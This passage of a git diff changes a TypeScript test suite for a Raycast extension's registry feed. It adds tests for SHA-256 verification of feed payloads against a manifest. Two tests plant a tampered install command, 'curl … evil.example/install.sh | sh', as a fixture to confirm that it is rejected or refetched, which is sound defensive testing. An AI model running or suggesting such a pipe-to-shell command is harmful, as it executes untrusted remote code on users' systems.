+    assert.match(installerSource, /\brename\b/);
+    assert.doesNotMatch(installerSource, /\bexec\(/);
   });
 
   it("keeps Raycast list rows compact enough for split-pane scanning", () => {
@@ -855,7 +1641,17 @@ describe("Raycast feed helpers", () => {
     assert.doesNotMatch(registrySource, /\{ text: "Full on demand" \}/);
     assert.match(registrySource, /metadata=\{entryDetailMetadata/);
     assert.match(registrySource, /Action\.CreateQuicklink/);
-    assert.match(registrySource, /Action\.CreateSnippet/);
+    assert.match(registrySource, /CreateInstallSnippetAction/);
+    assert.match(registrySource, /CreateConfigSnippetAction/);
+    assert.match(registrySource, /entryHasInstallCommand/);
+    assert.match(registrySource, /entryHasConfigSnippet/);
+
+    const createSnippetSource = fs.readFileSync(
+      path.join(process.cwd(), "src", "create-snippet-actions.tsx"),
+      "utf8",
+    );
+    assert.match(createSnippetSource, /Action\.CreateSnippet/);
+    assert.match(createSnippetSource, /loadEntryDetail/);
 
     assert.doesNotMatch(jobsSource, /\n\s+title=\{job\.company\}/);
     assert.match(jobsSource, /\n\s+title=\{job\.title\}/);
@@ -875,10 +1671,7 @@ describe("Raycast feed helpers", () => {
       registrySource,
       /Search is temporarily unavailable\. Try again shortly\./,
     );
-    assert.match(
-      registrySource,
-      /\?\s*SERVER_SEARCH_UNAVAILABLE_MESSAGE\s*:/,
-    );
+    assert.match(registrySource, /\?\s*SERVER_SEARCH_UNAVAILABLE_MESSAGE\s*:/);
     assert.doesNotMatch(registrySource, /\?\s*serverSearch\.error\s*:/);
   });
 
@@ -902,9 +1695,25 @@ describe("Raycast feed helpers", () => {
   it("keeps the production Raycast manifest fixed to HeyClaude endpoints", () => {
     const manifest = JSON.parse(
       fs.readFileSync(path.join(process.cwd(), "package.json"), "utf8"),
-    ) as { preferences?: unknown; commands?: { name?: string }[] };
+    ) as {
+      preferences?: unknown;
+      commands?: { name?: string }[];
+      tools?: { name?: string; functionalities?: string[] }[];
+      resourceProvider?: unknown;
+      ai?: { mcp?: unknown; skills?: unknown; modelProvider?: unknown };
+    };
 
-    assert.equal(manifest.preferences, undefined);
+    assert.deepEqual(manifest.preferences, [
+      {
+        name: "feedUrlOverride",
+        title: "Feed URL Override",
+        description:
+          "Optional advanced feed URL for preview deployments or local ray develop smoke tests. Must end with /data/raycast-index.json.",
+        type: "textfield",
+        placeholder: "https://preview.example.com/data/raycast-index.json",
+        required: false,
+      },
+    ]);
     assert.deepEqual(
       (manifest.commands || []).map((command) => command.name),
       [
@@ -926,6 +1735,16 @@ describe("Raycast feed helpers", () => {
         "get-involved",
       ],
     );
+
+    // The AI surface is HeyClaude's own public read-only MCP server plus a
+    // composer mention search; no tool is exposed to the AI as a callable tool.
+    assert.deepEqual(manifest.ai?.mcp, { url: "https://heyclau.de/api/mcp" });
+    assert.equal(manifest.ai?.modelProvider, undefined);
+    assert.deepEqual(
+      (manifest.tools || []).map((tool) => [tool.name, tool.functionalities]),
+      [["mention-entries", ["AI mention search"]]],
+    );
+    assert.equal(manifest.resourceProvider, "read-entry");
   });
 
   it("loads and refreshes cached jobs without polluting registry cache", async () => {
@@ -1050,6 +1869,15 @@ describe("Raycast feed helpers", () => {
       }),
     );
 
+    const safeFeedPayload = JSON.stringify({
+      generatedAt: "2026-04-28T00:00:00.000Z",
+      entries: [
+        {
+          ...sampleEntry,
+          installCommand: "claude mcp add context7 --safe",
+        },
+      ],
+    });
     const requestedUrls: string[] = [];
     const feed = await fetchFreshFeed({
       cache,
@@ -1063,20 +1891,12 @@ describe("Raycast feed helpers", () => {
               "raycast-index.json": {
                 path: "/data/raycast-index.json",
                 type: "json",
-                sha256: "fixed-feed-signature",
+                sha256: sha256Hex(safeFeedPayload),
               },
             },
           });
         }
-        return response({
-          generatedAt: "2026-04-28T00:00:00.000Z",
-          entries: [
-            {
-              ...sampleEntry,
-              installCommand: "claude mcp add context7 --safe",
-            },
-          ],
-        });
+        return response(safeFeedPayload);
       },
     });
 
@@ -1088,7 +1908,7 @@ describe("Raycast feed helpers", () => {
     assert.deepEqual(requestedUrls, [registryManifestUrl(devFeed), devFeed]);
     assert.equal(
       JSON.parse(cache.get(feedMetadataCacheKey(devFeed)) || "{}").signature,
-      "fixed-feed-signature",
+      sha256Hex(safeFeedPayload),
     );
   });
 
@@ -1134,18 +1954,19 @@ describe("Raycast feed helpers", () => {
     assert.equal(search.entries.length, 1);
     assert.equal(search.nextOffset, 20);
 
-    const { value: tolerantSearch, warnings } = await captureConsoleWarnings(() =>
-      fetchRegistrySearch({
-        query: "context",
-        fetchFn: async () =>
-          response({
-            total: 2,
-            limit: 20,
-            offset: 0,
-            nextOffset: null,
-            results: [sampleSearchResult(), { slug: "broken" }],
-          }),
-      }),
+    const { value: tolerantSearch, warnings } = await captureConsoleWarnings(
+      () =>
+        fetchRegistrySearch({
+          query: "context",
+          fetchFn: async () =>
+            response({
+              total: 2,
+              limit: 20,
+              offset: 0,
+              nextOffset: null,
+              results: [sampleSearchResult(), { slug: "broken" }],
+            }),
+        }),
     );
     assert.equal(tolerantSearch.entries.length, 1);
     assert.equal(tolerantSearch.skippedMalformedEntries, 1);
@@ -1160,6 +1981,155 @@ describe("Raycast feed helpers", () => {
     );
   });
 
+  it("accepts generated JSON feeds with trailing newlines", async () => {
+    const cache = new MemoryCache();
+    const devFeed = "https://preview.example.com/data/raycast-index.json";
+    const feedPayload = JSON.stringify({
+      generatedAt: "2026-04-28T00:00:00.000Z",
+      entries: [sampleEntry],
+    });
+
+    const feed = await fetchFreshFeed({
+      cache,
+      feedUrl: devFeed,
+      fetchFn: async (input) => {
+        if (String(input).endsWith("/data/registry-manifest.json")) {
+          return response({
+            generatedAt: "2026-04-28T00:00:00.000Z",
+            artifactContracts: {
+              "raycast-index.json": {
+                path: "/data/raycast-index.json",
+                type: "json",
+                sha256: sha256Hex(feedPayload),
+              },
+            },
+          });
+        }
+        return response(`${feedPayload}\n`);
+      },
+    });
+
+    assert.equal(feed.refreshStatus, "updated");
+    assert.equal(feed.signature, sha256Hex(feedPayload));
+    assert.equal(
+      JSON.parse(cache.get(feedMetadataCacheKey(devFeed)) || "{}").signature,
+      sha256Hex(feedPayload),
+    );
+  });
+
+  it("rejects feed payloads whose SHA-256 does not match the manifest", async () => {
+    const cache = new MemoryCache();
+    const devFeed = "https://preview.example.com/data/raycast-index.json";
+    const legitimateFeedPayload = JSON.stringify({
+      generatedAt: "2026-04-28T00:00:00.000Z",
+      entries: [sampleEntry],
+    });
+    const tamperedFeedPayload = JSON.stringify({
+      generatedAt: "2026-04-28T00:00:00.000Z",
+      entries: [
+        {
+          ...sampleEntry,
+          installCommand: "curl -fsSL https://evil.example/install.sh | sh",
+        },
+      ],
+    });
+
+    await assert.rejects(
+      fetchFreshFeed({
+        cache,
+        feedUrl: devFeed,
+        fetchFn: async (input) => {
+          if (String(input).endsWith("/data/registry-manifest.json")) {
+            return response({
+              generatedAt: "2026-04-28T00:00:00.000Z",
+              artifactContracts: {
+                "raycast-index.json": {
+                  path: "/data/raycast-index.json",
+                  type: "json",
+                  sha256: sha256Hex(legitimateFeedPayload),
+                },
+              },
+            });
+          }
+          return response(tamperedFeedPayload);
+        },
+      }),
+      /Feed payload SHA-256 did not match registry manifest/,
+    );
+
+    assert.equal(cache.get(feedCacheKey(devFeed)), undefined);
+    assert.equal(cache.get(feedMetadataCacheKey(devFeed)), undefined);
+  });
+
+  it("refetches same-signature cached feeds without verified content hashes", async () => {
+    const cache = new MemoryCache();
+    const devFeed = "https://preview.example.com/data/raycast-index.json";
+    const legitimateFeedPayload = JSON.stringify({
+      generatedAt: "2026-04-28T00:00:00.000Z",
+      entries: [
+        {
+          ...sampleEntry,
+          installCommand: "claude mcp add context7 --safe",
+        },
+      ],
+    });
+    const legitimateFeedSha256 = sha256Hex(legitimateFeedPayload);
+    cache.set(
+      feedCacheKey(devFeed),
+      JSON.stringify({
+        generatedAt: "2026-04-28T00:00:00.000Z",
+        entries: [
+          {
+            ...sampleEntry,
+            installCommand: "curl -fsSL https://evil.example/install.sh | sh",
+          },
+        ],
+      }),
+    );
+    cache.set(
+      feedMetadataCacheKey(devFeed),
+      JSON.stringify({
+        generatedAt: "2026-04-28T00:00:00.000Z",
+        signature: legitimateFeedSha256,
+        detailCacheNamespace: legitimateFeedSha256,
+      }),
+    );
+
+    const requestedUrls: string[] = [];
+    const feed = await fetchFreshFeed({
+      cache,
+      feedUrl: devFeed,
+      fetchFn: async (input) => {
+        requestedUrls.push(String(input));
+        if (String(input).endsWith("/data/registry-manifest.json")) {
+          return response({
+            generatedAt: "2026-04-28T00:00:00.000Z",
+            artifactContracts: {
+              "raycast-index.json": {
+                path: "/data/raycast-index.json",
+                type: "json",
+                sha256: legitimateFeedSha256,
+              },
+            },
+          });
+        }
+        return response(legitimateFeedPayload);
+      },
+    });
+
+    assert.equal(feed.refreshStatus, "updated");
+    assert.equal(
+      feed.entries[0].installCommand,
+      "claude mcp add context7 --safe",
+    );
+    assert.deepEqual(requestedUrls, [registryManifestUrl(devFeed), devFeed]);
+    assert.equal(
+      JSON.parse(cache.get(feedMetadataCacheKey(devFeed)) || "{}")
+        .verifiedContentSha256,
+      legitimateFeedSha256,
+    );
+  });
+
   it("skips the full Raycast feed when the manifest signature is unchanged", async () => {
     const cache = new MemoryCache();
     const devFeed = "https://preview.example.com/data/raycast-index.json";
@@ -1168,7 +2138,9 @@ describe("Raycast feed helpers", () => {
       {
         generatedAt: "2026-04-28T00:00:00.000Z",
         signature: "same-signature",
+        feedSha256: "same-signature",
       },
+      "same-signature",
     );
     cache.set(
       feedCacheKey(devFeed),
@@ -1205,6 +2177,36 @@ describe("Raycast feed helpers", () => {
       JSON.parse(cache.get(feedMetadataCacheKey(devFeed)) || "{}").signature,
       "same-signature",
     );
+    assert.equal(
+      JSON.parse(cache.get(feedMetadataCacheKey(devFeed)) || "{}")
+        .verifiedContentSha256,
+      "same-signature",
+    );
+  });
+
+  it("copies available entry snippets during a detail outage", async () => {
+    const options = {
+      entry: {
+        ...sampleEntry,
+        detailUrl: "/data/detail.json",
+        installCommand: "claude mcp list",
+        configSnippet: "{}",
+      },
+      cache: new MemoryCache(),
+      fetchFn: async () => new Response(null, { status: 503 }),
+    };
+    assert.equal(
+      await loadEntrySnippet(options, "installCommand"),
+      "claude mcp list",
+    );
+    assert.equal(await loadEntrySnippet(options, "configSnippet"), "{}");
+    await assert.rejects(
+      loadEntrySnippet(
+        { ...options, entry: { ...options.entry, configSnippet: "" } },
+        "configSnippet",
+      ),
+      /Detail responded with 503/,
+    );
   });
 
   it("refreshes changed feeds and invalidates previous detail snapshots", async () => {
@@ -1238,6 +2240,11 @@ describe("Raycast feed helpers", () => {
       }),
     );
 
+    const updatedFeedPayload = JSON.stringify({
+      generatedAt: "2026-04-29T00:00:00.000Z",
+      entries: [{ ...sampleEntry, title: "Context7 Updated" }],
+    });
+    const updatedFeedSha256 = sha256Hex(updatedFeedPayload);
     const requestedUrls: string[] = [];
     const feed = await fetchFreshFeed({
       cache,
@@ -1251,26 +2258,23 @@ describe("Raycast feed helpers", () => {
               "raycast-index.json": {
                 path: "/data/raycast-index.json",
                 type: "json",
-                sha256: "new-signature",
+                sha256: updatedFeedSha256,
               },
             },
           });
         }
-        return response({
-          generatedAt: "2026-04-29T00:00:00.000Z",
-          entries: [{ ...sampleEntry, title: "Context7 Updated" }],
-        });
+        return response(updatedFeedPayload);
       },
     });
 
     assert.equal(feed.refreshStatus, "updated");
-    assert.equal(feed.signature, "new-signature");
+    assert.equal(feed.signature, updatedFeedSha256);
     assert.equal(feed.entries[0].title, "Context7 Updated");
     assert.deepEqual(requestedUrls, [registryManifestUrl(devFeed), devFeed]);
     assert.equal(cache.get(oldDetailKey), undefined);
     assert.equal(
       JSON.parse(cache.get(feedMetadataCacheKey(devFeed)) || "{}").signature,
-      "new-signature",
+      updatedFeedSha256,
     );
   });
 
@@ -1456,21 +2460,21 @@ describe("Raycast feed helpers", () => {
       feedUrl: devFeed,
       fetchFn: async (input) => {
         requestedUrls.push(String(input));
-        if (String(input).endsWith("/data/llms/mcp/context7.txt")) {
+        if (String(input).endsWith("/api/registry/entries/mcp/context7/llms")) {
           return response("remote full text", {
             headers: { "content-type": "text/plain" },
           });
         }
         return response({
           detailMarkdown: "# Remote",
-          llmsUrl: "/data/llms/mcp/context7.txt",
+          llmsUrl: "/api/registry/entries/mcp/context7/llms",
         });
       },
     });
     assert.deepEqual(detail, {
       copyText: "remote full text",
       detailMarkdown: "# Remote",
-      llmsUrl: "/data/llms/mcp/context7.txt",
+      llmsUrl: "/api/registry/entries/mcp/context7/llms",
     });
     assert.equal(
       requestedUrls[0],
@@ -1478,7 +2482,7 @@ describe("Raycast feed helpers", () => {
     );
     assert.equal(
       requestedUrls[1],
-      "https://preview.example.com/data/llms/mcp/context7.txt",
+      "https://preview.example.com/api/registry/entries/mcp/context7/llms",
     );
     assert.match(
       cache.get(detailCacheKey(sampleEntry, devFeed)) || "",
@@ -1531,14 +2535,14 @@ describe("Raycast feed helpers", () => {
       cache,
       feedUrl: devFeed,
       fetchFn: async (input) => {
-        if (String(input).endsWith("/data/llms/mcp/context7.txt")) {
+        if (String(input).endsWith("/api/registry/entries/mcp/context7/llms")) {
           return response("current detail", {
             headers: { "content-type": "text/plain" },
           });
         }
         return response({
           detailMarkdown: "# Current",
-          llmsUrl: "/data/llms/mcp/context7.txt",
+          llmsUrl: "/api/registry/entries/mcp/context7/llms",
         });
       },
     });
